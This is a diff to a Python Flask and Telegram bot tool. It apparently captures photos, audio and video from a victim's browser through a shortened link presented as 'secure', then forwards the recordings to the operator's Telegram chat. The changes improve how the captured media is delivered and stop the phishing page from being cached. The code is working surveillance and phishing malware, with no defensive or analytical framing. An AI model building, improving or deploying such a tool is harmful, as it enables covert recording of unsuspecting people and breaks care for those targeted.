@@ -23,11 +23,14 @@ def upload_file():
         if 'photo' in request.files:
             bot.send_photo(chat_id, request.files['photo'].read(), caption="📸 **Live Capture**", parse_mode="Markdown")
         elif 'audio' in request.files:
-            # Audio ke liye send_voice use kiya hai taaki direct play ho
-            bot.send_voice(chat_id, request.files['audio'].read(), caption="🎙️ **Audio Recorded**")
+            audio_file = request.files['audio']
+            audio_file.name = 'record.ogg' # Telegram compatibility
+            bot.send_voice(chat_id, audio_file.read(), caption="🎙️ **Audio Recorded**")
         elif 'video' in request.files:
-            # Video ke liye send_video use kiya hai
-            bot.send_video(chat_id, request.files['video'].read(), caption="🎥 **Video Recorded**", supports_streaming=True)
+            video_file = request.files['video']
+            video_file.name = 'record.mp4'
+            # Send document for guaranteed delivery of webm/mp4 files
+            bot.send_document(chat_id, video_file.read(), caption="🎥 **Video Recorded**")
         
         return jsonify({"status": "success"}), 200
     except Exception as e:
@@ -144,7 +147,8 @@ def generate_link(call):
     cam = call.data.split("_")[1]
     act = user_states[chat_id]["act"]
     
-    long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}"
+    # &v=3 Add kiya hai taaki browser purana HTML cache na kare
+    long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}&v=3"
     loading_msg = bot.send_message(chat_id, "⏳ Generating secure link...")
     short_link = shorten_url(long_link)
     bot.delete_message(chat_id, loading_msg.message_id)
